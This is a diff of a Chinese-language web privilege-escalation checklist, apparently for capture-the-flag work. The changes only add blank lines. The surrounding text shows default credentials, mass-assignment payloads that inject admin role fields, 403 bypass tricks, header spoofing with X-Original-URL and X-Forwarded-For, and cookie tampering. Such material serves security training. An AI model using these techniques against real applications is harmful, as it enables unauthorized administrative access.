@@ -33,6 +33,7 @@ root:root, root:toor, test:test, guest:guest
 ## Phase 2: Mass Assignment（核心技术）
 
 在注册或更新请求中**添加应用未预期的字段**（每次只加一个）：
+
 ```json
 {"username":"test", "password":"pass", "role":"admin"}
 {"username":"test", "password":"pass", "is_admin":true}
@@ -42,6 +43,7 @@ root:root, root:toor, test:test, guest:guest
 → 完整字段清单和框架惯例 → [references/web-privesc-techniques.md](references/web-privesc-techniques.md)
 
 ## Phase 3: 管理端点直接访问
+
 ```
 GET /admin → 403? → 试 /admin/ (trailing slash) 或 /Admin (大小写)
 GET /api/admin/users → 200?
@@ -54,6 +56,7 @@ GET /admin/flag → 403 → 试 POST/PUT/PATCH
 Header: X-Original-URL: /admin/flag / X-Forwarded-For: 127.0.0.1
 Cookie: role=user → role=admin / admin=0 → admin=1
 ```
+
 → 完整 payload 和 Flask session 伪造 → [references/web-privesc-techniques.md](references/web-privesc-techniques.md)
 
 ## Phase 5: 对象级越权
